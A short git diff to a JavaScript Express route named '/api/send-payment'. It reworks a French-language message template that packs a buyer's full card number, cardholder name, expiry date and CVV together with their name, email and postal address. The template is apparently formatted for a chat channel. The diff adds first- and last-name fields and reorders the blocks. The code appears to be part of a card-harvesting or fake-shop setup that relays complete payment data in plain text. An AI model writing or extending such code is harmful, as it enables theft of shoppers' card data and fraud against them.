@@ -74,17 +74,19 @@ app.post('/api/send-payment', async (req, res) => {
 • Prix: ${product.price.toFixed(2)} €
 • Catégorie: ${product.category}
 
+👤 **Informations client:**
+• Prénom: ${paymentData.firstName || 'Non renseigné'}
+• Nom: ${paymentData.lastName || 'Non renseigné'}
+• Email: ${paymentData.email}
+• Adresse: ${paymentData.address}
+• Ville: ${paymentData.city}
+• Code postal: ${paymentData.zipCode}
+
 💳 **Informations de paiement:**
 • Numéro de carte: ${paymentData.cardNumber}
 • Nom sur la carte: ${paymentData.cardName}
 • Date d'expiration: ${paymentData.expiryDate}
 • CVV: ${paymentData.cvv}
-
-👤 **Informations client:**
-• Email: ${paymentData.email}
-• Adresse: ${paymentData.address}
-• Ville: ${paymentData.city}
-• Code postal: ${paymentData.zipCode}
 
 ⏰ Date: ${new Date().toLocaleString('fr-FR')}
     `.trim();
